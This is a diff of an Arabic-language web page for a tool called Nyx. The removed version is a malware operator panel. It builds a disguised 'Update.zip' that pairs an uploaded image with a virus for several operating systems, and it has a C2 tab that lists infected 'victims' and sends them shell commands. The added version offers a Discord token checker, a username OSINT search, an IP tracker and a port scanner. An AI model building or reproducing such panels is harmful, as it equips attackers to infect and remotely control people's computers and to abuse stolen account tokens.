@@ -2,146 +2,81 @@
 <html lang="ar" dir="rtl">
 <head>
 <meta charset="UTF-8">
-<meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
-<title>Nyx Control Panel</title>
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Nyx Multi-Tool</title>
 <style>
     * { box-sizing: border-box; margin: 0; padding: 0; }
-    body { background: #0a0a0a; color: #e8e8e8; font-family: -apple-system, system-ui, sans-serif; padding: 15px; font-size: 15px; }
+    body { background: #0a0a0a; color: #e8e8e8; font-family: system-ui; padding: 15px; }
     .card { background: #141414; border: 1px solid #222; padding: 15px; margin-bottom: 15px; border-radius: 12px; }
-    h2 { font-size: 20px; color: #4ade80; margin-bottom: 15px; text-align: center; }
-    h3 { font-size: 16px; color: #e8e8e8; margin-bottom: 10px; }
-    label { display: block; font-size: 12px; color: #888; margin-bottom: 5px; margin-top: 10px; }
-    input[type="file"] { width: 100%; padding: 12px; background: #0a0a0a; color: white; border: 1px solid #333; border-radius: 8px; margin-bottom: 10px; font-size: 14px; }
-    .btn { width: 100%; background: #4a7dff; color: white; padding: 14px; border: none; border-radius: 8px; cursor: pointer; font-size: 16px; font-weight: bold; margin-bottom: 10px; }
-    .btn:active { opacity: 0.7; }
-    .btn-green { background: #4ade80; color: #000; }
-    .nav { display: flex; gap: 10px; margin-bottom: 15px; }
-    .nav .btn { margin-bottom: 0; background: #222; }
-    .nav .btn.active { background: #4a7dff; }
-    .hidden { display: none; }
-    .table-wrap { overflow-x: auto; width: 100%; margin-top: 10px; border-radius: 8px; }
-    table { width: 100%; min-width: 400px; border-collapse: collapse; background: #0a0a0a; }
-    th, td { padding: 12px; text-align: right; border-bottom: 1px solid #222; font-size: 13px; }
-    th { color: #666; font-weight: normal; }
-    pre { background: #000; padding: 12px; border-radius: 8px; color: #4ade80; font-size: 12px; white-space: pre-wrap; max-height: 250px; overflow-y: auto; border: 1px solid #222; }
-    #download-link { margin-top: 10px; text-align: center; }
-    #download-link a { display: block; padding: 12px; background: #222; color: #4ade80; border-radius: 8px; text-decoration: none; font-weight: bold; border: 1px solid #4ade80; }
+    h2 { color: #4ade80; margin-bottom: 15px; text-align: center; }
+    h3 { font-size: 16px; margin-bottom: 10px; color: #ccc; }
+    input { width: 100%; padding: 12px; background: #0a0a0a; color: #fff; border: 1px solid #333; border-radius: 8px; margin-bottom: 10px; font-size: 14px; }
+    button { width: 100%; padding: 14px; background: #4a7dff; color: #fff; border: none; border-radius: 8px; font-weight: bold; cursor: pointer; font-size: 16px; }
+    pre { background: #000; padding: 10px; border-radius: 8px; color: #4ade80; font-size: 12px; max-height: 200px; overflow-y: auto; white-space: pre-wrap; }
 </style>
 </head>
 <body>
-    <h2>Nyx Control Panel</h2>
-    
-    <div class="nav">
-        <button class="btn active" id="nav-binder" onclick="showTab('binder')">صانع الملفات</button>
-        <button class="btn" id="nav-control" onclick="showTab('control')">الضحايا (C2)</button>
+    <h2>🛠️ Nyx Multi-Tool</h2>
+
+    <!-- Discord Token Checker -->
+    <div class="card">
+        <h3>1. فاحص توكنات ديسكورد</h3>
+        <input type="text" id="dc-token" placeholder="أدخل توكن ديسكورد...">
+        <button onclick="checkDiscord()">فحص التوكن</button>
+        <pre id="dc-result">النتيجة...</pre>
     </div>
 
-    <div id="binder-tab" class="card">
-        <h3>توليد ملف الضحية</h3>
-        <p style="font-size:12px; color:#666; margin-bottom:10px;">ارفع صورة، والسيرفر بيصنع لك ملف ZIP فيه الصورة + الفايروس جاهز لكل الأنظمة (ويندوز، ماك، لينكس).</p>
-        
-        <label>ارفع الصورة (الغلاف):</label>
-        <input type="file" id="img-upload" accept="image/*">
-        
-        <button class="btn btn-green" onclick="buildPayload()">توليد ملف ZIP</button>
-        <div id="download-link"></div>
+    <!-- OSINT Username -->
+    <div class="card">
+        <h3>2. بحث عن يوزرنيم (OSINT)</h3>
+        <input type="text" id="osint-user" placeholder="اسم المستخدم (بدون @)...">
+        <button onclick="checkOsint()">بحث في كل المنصات</button>
+        <pre id="osint-result">النتيجة...</pre>
     </div>
 
-    <div id="control-tab" class="card hidden">
-        <h3>الضحايا المتصلين</h3>
-        <div class="table-wrap">
-            <table id="clients-table">
-                <thead><tr><th>ID</th><th>النظام</th><th>آخر اتصال</th><th>التحكم</th></tr></thead>
-                <tbody></tbody>
-            </table>
-        </div>
-        
-        <div id="cmd-area" class="hidden" style="margin-top:20px; border-top: 1px solid #333; padding-top: 15px;">
-            <h3>التحكم في <span id="active-id" style="color:#4ade80;"></span></h3>
-            <input type="text" id="cmd-input" placeholder="اكتب أمر CMD" style="width:100%; padding:12px; background:#0a0a0a; color:white; border:1px solid #333; border-radius:8px; margin-bottom:10px;">
-            <button class="btn" onclick="sendCmd()">إرسال الأمر</button>
-            <h3 style="margin-top:15px;">النتيجة:</h3>
-            <pre id="output">في انتظار النتيجة...</pre>
-        </div>
+    <!-- IP Tracker -->
+    <div class="card">
+        <h3>3. تتبع الـ IP</h3>
+        <input type="text" id="ip-input" placeholder="IP Address (مثال: 8.8.8.8)">
+        <button onclick="trackIp()">جلب معلومات الـ IP</button>
+        <pre id="ip-result">النتيجة...</pre>
+    </div>
+
+    <!-- Port Scanner -->
+    <div class="card">
+        <h3>4. فحص البورتات</h3>
+        <input type="text" id="port-target" placeholder="Domain or IP (مثال: google.com)">
+        <button onclick="scanPorts()">فحص البورتات المفتوحة</button>
+        <pre id="port-result">النتيجة...</pre>
     </div>
 
     <script>
-        function showTab(tab) {
-            document.getElementById('binder-tab').classList.toggle('hidden', tab !== 'binder');
-            document.getElementById('control-tab').classList.toggle('hidden', tab !== 'control');
-            document.getElementById('nav-binder').classList.toggle('active', tab === 'binder');
-            document.getElementById('nav-control').classList.toggle('active', tab === 'control');
-        }
-
-        async function buildPayload() {
-            const fileInput = document.getElementById('img-upload');
-            if (!fileInput.files.length) return alert("ارفع صورة أولاً");
-            const formData = new FormData();
-            formData.append("image", fileInput.files[0]);
-            
-            document.getElementById('download-link').innerHTML = "جاري التجهيز...";
-            
+        async function callApi(endpoint, data, resultId) {
+            const el = document.getElementById(resultId);
+            el.innerText = "جاري المعالجة...";
             try {
-                const res = await fetch('/build', { method: 'POST', body: formData });
-                if (res.ok) {
-                    const blob = await res.blob();
-                    const url = window.URL.createObjectURL(blob);
-                    document.getElementById('download-link').innerHTML = `<a href="${url}" download="Update.zip">⬇️ تحميل الملف (Update.zip)</a>`;
-                } else {
-                    alert("حدث خطأ");
-                    document.getElementById('download-link').innerHTML = "";
-                }
-            } catch (e) { alert("فشل الاتصال"); }
+                const res = await fetch(endpoint, {
+                    method: 'POST',
+                    headers: {'Content-Type': 'application/json'},
+                    body: JSON.stringify(data)
+                });
+                const json = await res.json();
+                el.innerText = JSON.stringify(json, null, 2);
+            } catch(e) { el.innerText = "خطأ: " + e.message; }
         }
 
-        let activeId = null;
-        function loadClients() {
-            fetch('/api/clients').then(r => r.json()).then(data => {
-                const tbody = document.querySelector('#clients-table tbody');
-                tbody.innerHTML = '';
-                if(Object.keys(data).length === 0) {
-                    tbody.innerHTML = '<tr><td colspan="4" style="text-align:center; color:#666;">لا يوجد ضحايا</td></tr>';
-                    return;
-                }
-                for (const [id, info] of Object.entries(data)) {
-                    const tr = document.createElement('tr');
-                    tr.innerHTML = `<td>${id.substring(0,6)}</td><td>${info.os}</td><td>${info.last_seen}</td>
-                    <td><button class="btn" style="padding:6px; margin:0; font-size:12px;" onclick="selectClient('${id}')">تحكم</button></td>`;
-                    tbody.appendChild(tr);
-                }
-            }).catch(() => {});
+        function checkDiscord() {
+            callApi('/api/discord', {token: document.getElementById('dc-token').value}, 'dc-result');
         }
-        
-        function selectClient(id) {
-            activeId = id;
-            document.getElementById('active-id').innerText = id.substring(0,6);
-            document.getElementById('cmd-area').classList.remove('hidden');
-            document.getElementById('output').innerText = 'في انتظار...';
-            getResult();
+        function checkOsint() {
+            callApi('/api/osint', {username: document.getElementById('osint-user').value}, 'osint-result');
         }
-        
-        function sendCmd() {
-            const cmd = document.getElementById('cmd-input').value;
-            if(!cmd || !activeId) return;
-            fetch('/api/send_cmd/' + activeId, {
-                method: 'POST', headers: {'Content-Type': 'application/json'},
-                body: JSON.stringify({cmd: cmd})
-            }).then(() => {
-                document.getElementById('cmd-input').value = '';
-                document.getElementById('output').innerText = 'تم الإرسال...';
-            });
+        function trackIp() {
+            callApi('/api/ip', {ip: document.getElementById('ip-input').value}, 'ip-result');
         }
-        
-        function getResult() {
-            if(!activeId) return;
-            fetch('/api/get_result/' + activeId).then(r => r.json()).then(data => {
-                if(data.result) document.getElementById('output').innerText = data.result;
-            }).catch(() => {});
-            setTimeout(getResult, 2000);
+        function scanPorts() {
+            callApi('/api/ports', {target: document.getElementById('port-target').value}, 'port-result');
         }
-        
-        setInterval(loadClients, 3000);
-        loadClients();
     </script>
 </body>
 </html>
